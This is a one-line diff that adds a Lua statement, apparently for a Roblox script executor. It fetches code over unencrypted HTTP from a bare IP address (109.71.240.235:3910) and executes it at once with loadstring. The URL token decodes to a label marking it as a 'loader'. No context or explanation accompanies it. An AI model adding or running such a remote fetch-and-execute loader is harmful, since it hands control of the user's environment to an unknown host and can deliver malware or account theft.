@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://109.71.240.235:3910/api/run/eyJpZCI6ImUzOTc2ZDZhLTdlZWQtNDQ5Yy1iY2MzLWVkYTU0NWNjNWQxNCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
